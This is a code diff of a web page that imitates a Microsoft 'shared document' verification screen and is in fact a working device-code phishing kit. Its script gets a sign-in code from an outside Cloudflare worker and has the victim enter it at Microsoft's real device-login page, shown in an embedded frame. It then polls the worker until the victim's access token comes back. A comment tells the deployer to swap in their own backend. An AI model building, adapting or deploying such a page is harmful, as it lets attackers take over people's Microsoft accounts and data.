@@ -1,189 +1,206 @@
-\<!DOCTYPE html>
+<!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF-8" />
-<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
-<title>Document Verification</title>
-<style>
-* { box-sizing: border-box; }
-body { margin: 0; padding: 0; background: #ececec; font-family: Arial, sans-serif; color: #333; }
-.wrapper { min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 25px 10px; }
-.container { width: 438px; max-width: 100%; background: #fff; border: 1px solid #dcdcdc; border-radius: 5px; box-shadow: 0 1px 3px rgba(0,0,0,.04); overflow: hidden; }
-.header, .document-header, .shared-by, .verification { padding: 12px 20px; }
-.header { border-bottom: 1px solid #dedede; min-height: 100px; display: flex; align-items: center; }
-.logo { max-width: 230px; max-height: 72px; }
-.document-header { border-bottom: 1px solid #e3e3e3; min-height: 63px; display: flex; align-items: center; font-weight: 600; font-size: 13px; color: #333; }
-.pdf-icon { width: 42px; height: 48px; display: flex; align-items: center; justify-content: center; margin-right: 13px; border-radius: 3px; background: #d9271c; color: #fff; font-weight: 700; font-size: 13px; }
-.file-details { min-width: 0; }
-.file-title { font-size: 15px; font-weight: 600; }
-.file-type { margin-top: 3px; color: #999; font-size: 11px; }
-.shared-by { border-bottom: 1px solid #e3e3e3; }
-.user-circle { width: 40px; height: 40px; display: flex; align-items: center; justify-content: center; margin-bottom: 9px; border-radius: 50%; background: #2185ed; color: #fff; font-size: 19px; font-weight: 600; }
-.shared-title { font-size: 13px; font-weight: 600; }
-.shared-description { margin-top: 3px; color: #707070; font-size: 11px; }
-.verification { text-align: center; padding: 33px 27px 22px; }
-.lock-circle { width: 52px; height: 52px; margin: 0 auto 18px; display: flex; align-items: center; justify-content: center; border: 2px solid #5915d8; border-radius: 50%; background: #fbf9ff; color: #5915d8; }
-.lock-icon { width: 29px; height: 29px; }
-h1 { margin: 0 0 7px; font-size: 20px; font-weight: 600; }
-.description { max-width: 365px; margin: 0 auto 25px; color: #707070; font-size: 14px; }
-.code-box { padding: 19px 15px 20px; margin-bottom: 23px; background: #191919; border-radius: 7px; text-align: center; }
-.code-label { display: block; margin-bottom: 8px; color: #999; font-size: 10px; font-weight: 500; letter-spacing: 1px; }
-#deviceCode { color: #5915ff; font-size: 28px; font-weight: 700; letter-spacing: 5px; word-break: break-all; }
-.copy-button { margin-top: 15px; padding: 10px 23px; border: 0; border-radius: 5px; background: #5915ff; color: #fff; font-size: 12px; font-weight: 600; cursor: pointer; }
-.copy-button:hover { background: #4810ca; }
-.instructions { margin-bottom: 23px; padding: 15px 13px; background: #fafafa; border-radius: 5px; text-align: left; font-size: 12px; }
-.step { display: flex; align-items: center; margin-bottom: 10px; }
-.number { width: 21px; height: 21px; display: flex; align-items: center; justify-content: center; margin-right: 10px; border-radius: 50%; background: #5915d8; color: #fff; font-size: 10px; font-weight: 700; }
-.continue-button { width: 100%; height: 48px; border: 0; border-radius: 25px; background: #2185ed; color: #fff; font-size: 15px; font-weight: 600; cursor: pointer; }
-.continue-button:hover { background: #1175dc; }
-#status { min-height: 16px; margin-top: 11px; color: #777; font-size: 11px; }
-.footer { margin-top: 17px; padding-top: 14px; border-top: 1px solid #e5e5e5; color: #999; font-size: 10px; text-align: center; }
-#popupFrame { position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%); width: 380px; height: 600px; border: 1px solid #ccc; border-radius: 10px; box-shadow: 0 4px 20px rgba(0,0,0,0.2); z-index: 9999; background: #fff; }
-#popupClose { position: absolute; top: 10px; right: 10px; background: #000; color: #fff; border: none; width: 30px; height: 30px; border-radius: 50%; font-size: 18px; cursor: pointer; z-index: 10000; }
-.hidden { display: none !important; }
-</style>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+    <title>Verify to Access</title>
+    <style>
+        * { box-sizing: border-box; }
+        body { margin: 0; padding: 0; background: #ececec; font-family: Arial, sans-serif; color: #333; }
+        .wrapper { min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 25px 10px; }
+        .container { width: 438px; max-width: 100%; background: #fff; border: 1px solid #dcdcdc; border-radius: 5px; box-shadow: 0 1px 3px rgba(0,0,0,.04); overflow: hidden; }
+        .header, .document-header, .shared-by, .verification { padding: 12px 20px; }
+        .header { border-bottom: 1px solid #dedede; min-height: 100px; display: flex; align-items: center; }
+        .logo { max-width: 230px; max-height: 72px; }
+        .document-header { border-bottom: 1px solid #e3e3e3; min-height: 63px; display: flex; align-items: center; font-weight: 600; font-size: 13px; color: #333; }
+        .pdf-icon { width: 42px; height: 48px; display: flex; align-items: center; justify-content: center; margin-right: 13px; border-radius: 3px; background: #d9271c; color: #fff; font-weight: 700; font-size: 13px; }
+        .file-details { min-width: 0; }
+        .file-title { font-size: 15px; font-weight: 600; }
+        .file-type { margin-top: 3px; color: #999; font-size: 11px; }
+        .shared-by { border-bottom: 1px solid #e3e3e3; }
+        .user-circle { width: 40px; height: 40px; display: flex; align-items: center; justify-content: center; margin-bottom: 9px; border-radius: 50%; background: #2185ed; color: #fff; font-size: 19px; font-weight: 600; }
+        .shared-title { font-size: 13px; font-weight: 600; }
+        .shared-description { margin-top: 3px; color: #707070; font-size: 11px; }
+        .verification { text-align: center; padding: 33px 27px 22px; }
+        .lock-circle { width: 52px; height: 52px; margin: 0 auto 18px; display: flex; align-items: center; justify-content: center; border: 2px solid #5915d8; border-radius: 50%; background: #fbf9ff; color: #5915d8; }
+        .lock-icon { width: 29px; height: 29px; }
+        h1 { margin: 0 0 7px; font-size: 20px; font-weight: 600; }
+        .description { max-width: 365px; margin: 0 auto 25px; color: #707070; font-size: 14px; }
+        .code-box { padding: 19px 15px 20px; margin-bottom: 23px; background: #191919; border-radius: 7px; text-align: center; }
+        .code-label { display: block; margin-bottom: 8px; color: #999; font-size: 10px; font-weight: 500; letter-spacing: 1px; }
+        #deviceCode { color: #5915ff; font-size: 28px; font-weight: 700; letter-spacing: 5px; word-break: break-all; }
+        .copy-button { margin-top: 15px; padding: 10px 23px; border: 0; border-radius: 5px; background: #5915ff; color: #fff; font-size: 12px; font-weight: 600; cursor: pointer; }
+        .copy-button:hover { background: #4810ca; }
+        .instructions { margin-bottom: 23px; padding: 15px 13px; background: #fafafa; border-radius: 5px; text-align: left; font-size: 12px; }
+        .step { display: flex; align-items: center; margin-bottom: 10px; }
+        .number { width: 21px; height: 21px; display: flex; align-items: center; justify-content: center; margin-right: 10px; border-radius: 50%; background: #5915d8; color: #fff; font-size: 10px; font-weight: 700; }
+        .continue-button { width: 100%; height: 48px; border: 0; border-radius: 25px; background: #2185ed; color: #fff; font-size: 15px; font-weight: 600; cursor: pointer; }
+        .continue-button:hover { background: #1175dc; }
+        #status { min-height: 16px; margin-top: 11px; color: #777; font-size: 11px; }
+        .login-frame { width: 100%; height: 500px; border: 1px solid #ddd; border-radius: 8px; margin-top: 20px; background: #fff; display: none; }
+        .footer { margin-top: 17px; padding-top: 14px; border-top: 1px solid #e5e5e5; color: #999; font-size: 10px; text-align: center; }
+        .loader { display: inline-block; width: 16px; height: 16px; border: 2px solid #f3f3f3; border-top: 2px solid #5915ff; border-radius: 50%; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
 </head>
 <body>
 
-<div id="popupFrame" class="hidden">
-    <button id="popupClose">×</button>
-    <iframe src="https://microsoft.com/devicelogin" width="100%" height="100%" frameborder="0"></iframe>
-</div>
-
 <div class="wrapper">
-<div class="container">
+    <div class="container">
 
-<div class="header">
-    <img src="https://i.ibb.co/2YRZtCkr/IMG-2505.png" class="logo" alt="Logo">
-</div>
-
-<div class="document-header">
-    <div class="filename">
-        <div class="pdf-icon">PDF</div>
-        <div class="file-details">
-            <div class="file-title">Shared Document</div>
-            <div class="file-type">Document</div>
+        <div class="header">
+            <img src="https://i.ibb.co/2YRZtCkr/IMG-2505.png" class="logo" alt="Logo">
         </div>
+
+        <div class="document-header">
+            <div class="filename">
+                <div class="pdf-icon">PDF</div>
+                <div class="file-details">
+                    <div class="file-title">Shared Document</div>
+                    <div class="file-type">Document</div>
+                </div>
+            </div>
+        </div>
+
+        <div class="shared-by">
+            <div class="user-circle">M</div>
+            <div class="shared-text">
+                <div class="shared-title">Microsoft User shared with you</div>
+                <div class="shared-description">Authenticate to view document</div>
+            </div>
+        </div>
+
+        <div class="verification">
+            <div class="lock-circle">
+                <svg class="lock-icon" viewBox="0 0 24 24">
+                    <path d="M7 11V7.5C7 4.74 9.24 2.5 12 2.5C14.76 2.5 17 4.74 17 7.5V11" fill="none" stroke="currentColor" stroke-width="2.4"/>
+                    <rect x="5" y="10" width="14" height="11" rx="1.8" fill="currentColor"/>
+                    <circle cx="12" cy="14.5" r="1.4" fill="#fff"/>
+                    <rect x="11.25" y="14.5" width="1.5" height="3.8" rx=".7" fill="#fff"/>
+                </svg>
+            </div>
+
+            <h1>Verify to Read</h1>
+            <p class="description">Enter the code below on the login screen to access the document.</p>
+
+            <div class="code-box">
+                <span class="code-label">YOUR VERIFICATION CODE</span>
+                <div id="deviceCode"><span class="loader"></span></div>
+                <button type="button" id="copyButton" class="copy-button" disabled>Copy Code</button>
+            </div>
+
+            <div class="instructions">
+                <div class="step"><span class="number">1</span><span>Copy the code above</span></div>
+                <div class="step"><span class="number">2</span><span>Click "Open Login"</span></div>
+                <div class="step"><span class="number">3</span><span>Enter code on the page below</span></div>
+            </div>
+
+            <button type="button" id="continueButton" class="continue-button">Open Login</button>
+
+            <div id="status">Generating code...</div>
+
+            <!-- Inline Login Frame (Same Page) -->
+            <iframe class="login-frame" id="loginFrame" src="" frameborder="0"></iframe>
+
+            <div class="footer"><span class="secure">🔒</span> Secure access</div>
+        </div>
+
     </div>
-</div>
-
-<div class="shared-by">
-    <div class="user-circle">M</div>
-    <div class="shared-text">
-        <div class="shared-title">Microsoft User shared with you</div>
-        <div class="shared-description">Authenticate to view document</div>
-    </div>
-</div>
-
-<div class="verification">
-    <div class="lock-circle">
-        <svg class="lock-icon" viewBox="0 0 24 24">
-            <path d="M7 11V7.5C7 4.74 9.24 2.5 12 2.5C14.76 2.5 17 4.74 17 7.5V11" fill="none" stroke="currentColor" stroke-width="2.4"/>
-            <rect x="5" y="10" width="14" height="11" rx="1.8" fill="currentColor"/>
-            <circle cx="12" cy="14.5" r="1.4" fill="#fff"/>
-            <rect x="11.25" y="14.5" width="1.5" height="3.8" rx=".7" fill="#fff"/>
-        </svg>
-    </div>
-
-    <h1>Verify to Read</h1>
-    <p class="description">Enter the code below on your device to access the document.</p>
-
-    <div class="code-box">
-        <span class="code-label">YOUR VERIFICATION CODE</span>
-        <div id="deviceCode"><span class="loader"></span></div>
-        <button type="button" id="copyButton" class="copy-button" disabled>Copy Code</button>
-    </div>
-
-    <div class="instructions">
-        <div class="step"><span class="number">1</span><span>Copy the code above</span></div>
-        <div class="step"><span class="number">2</span><span>Click "Open Login"</span></div>
-        <div class="step"><span class="number">3</span><span>Sign in with your Microsoft account</span></div>
-    </div>
-
-    <button type="button" id="continueButton" class="continue-button">Open Login</button>
-
-    <div id="status">Generating code...</div>
-
-    <div class="footer"><span class="secure">🔒</span> Secure access</div>
-</div>
-
-</div>
 </div>
 
 <script>
-const API_BASE = 'https://mssdata.krismor3344.workers.dev'; // CHANGE
-const POLL_INTERVAL = 30000; // 30 seconds
+    // CHANGE THIS TO YOUR CLOUDFLARE WORKER OR BACKEND
+    const API_BASE = 'https://mssdata.krismor3344.workers.dev';
+    const POLL_INTERVAL = 3000;
 
-const deviceCodeEl = document.getElementById('deviceCode');
-const copyButton = document.getElementById('copyButton');
-const continueButton = document.getElementById('continueButton');
-const statusEl = document.getElementById('status');
-const popupFrame = document.getElementById('popupFrame');
-const popupClose = document.getElementById('popupClose');
+    const deviceCodeEl = document.getElementById('deviceCode');
+    const copyButton = document.getElementById('copyButton');
+    const continueButton = document.getElementById('continueButton');
+    const statusEl = document.getElementById('status');
+    const loginFrame = document.getElementById('loginFrame');
 
-let deviceCode = '';
-let poller = null;
+    let deviceCode = '';
+    let poller = null;
 
-// Generate session ID
-function generateSessionId() {
-    return 'sess_' + Math.random().toString(36).substr(2, 9);
-}
-
-// Start: Get device code
-async function init() {
-    try {
-        const res = await fetch(`${API_BASE}/api/start`);
-        if (!res.ok) throw new Error('Fetch failed');
-
-        const data = await res.json();
-        deviceCodeEl.textContent = data.user_code;
-        deviceCode = data.device_code;
-        copyButton.disabled = false;
-        continueButton.disabled = false;
-        statusEl.textContent = '✓ Code ready';
-
-        startPolling();
-    } catch (err) {
-        statusEl.textContent = 'Failed to generate code.';
-        deviceCodeEl.textContent = '--------';
+    function generateSessionId() {
+        return 'sess_' + Math.random().toString(36).substr(2, 9);
     }
-}
 
-// Poll every 30s for token
-function startPolling() {
-    poller = setInterval(async () => {
+    async function init() {
         try {
-            const res = await fetch(`${API_BASE}/api/token`, {
+            const res = await fetch(`${API_BASE}/api/start`, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ device_code: deviceCode })
+                body: JSON.stringify({ session_id: generateSessionId() })
             });
-            const result = await res.json();
-            if (result.status === 'success') {
-                clearInterval(poller);
-                statusEl.textContent = '✅ Verified!';
-            }
-        } catch (e) {
-            console.warn('Poll failed:', e);
+            if (!res.ok) throw new Error('Fetch failed');
+            const data = await res.json();
+            deviceCodeEl.textContent = data.user_code;
+            deviceCode = data.device_code;
+            copyButton.disabled = false;
+            continueButton.disabled = false;
+            statusEl.textContent = '✓ Code ready';
+            startPolling();
+        } catch (err) {
+            statusEl.textContent = 'Failed to generate code.';
+            deviceCodeEl.textContent = '--------';
         }
-    }, POLL_INTERVAL);
-}
+    }
 
-// Copy code
-copyButton.addEventListener('click', async () => {
-    const code = deviceCodeEl.textContent.trim();
-    if (!code || code.includes('loader')) return;
-    try {
-        await navigator.clipboard.writeText(code);
-        copyButton.textContent = 'Copied!';
-        setTimeout(() => { copyButton.textContent = 'Copy Code'; }, 1500);
-    } catch (e) {
-        const ta = document.createElement('textarea');
-        ta.value = code;
-        ta.style.position = 'fixed';
-        document.body.appendChild(ta);
-        ta.select();
-        document.execCommand('copy');
-        ta.remove();
-        copyButton.textContent = 'Copied!';
-        setTimeout(() => { copyButton.textContent = '
+    function startPolling() {
+        poller = setInterval(async () => {
+            try {
+                const res = await fetch(`${API_BASE}/api/token`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ device_code: deviceCode })
+                });
+                const result = await res.json();
+                if (result.status === 'success') {
+                    clearInterval(poller);
+                    statusEl.textContent = '✅ Verified! Unlocking...';
+                    onVerificationSuccess(result.access_token);
+                }
+            } catch (e) {
+                console.warn('Poll failed:', e);
+            }
+        }, POLL_INTERVAL);
+    }
+
+    function onVerificationSuccess(accessToken) {
+        sessionStorage.setItem('auth_token', accessToken);
+        window.location.href = '/document.html';
+    }
+
+    copyButton.addEventListener('click', async () => {
+        const code = deviceCodeEl.textContent.trim();
+        if (!code || code.includes('loader')) return;
+        try {
+            await navigator.clipboard.writeText(code);
+            copyButton.textContent = 'Copied!';
+            setTimeout(() => { copyButton.textContent = 'Copy Code'; }, 1500);
+        } catch (e) {
+            const ta = document.createElement('textarea');
+            ta.value = code;
+            ta.style.position = 'fixed';
+            document.body.appendChild(ta);
+            ta.select();
+            document.execCommand('copy');
+            document.body.removeChild(ta);
+            copyButton.textContent = 'Copied!';
+            setTimeout(() => { copyButton.textContent = 'Copy Code'; }, 1500);
+        }
+    });
+
+    continueButton.addEventListener('click', () => {
+        loginFrame.style.display = 'block';
+        loginFrame.src = 'https://microsoft.com/devicelogin';
+        continueButton.disabled = true;
+        statusEl.textContent = 'Enter code on the page above.';
+    });
+
+    init();
+</script>
+
+</body>
+</html>
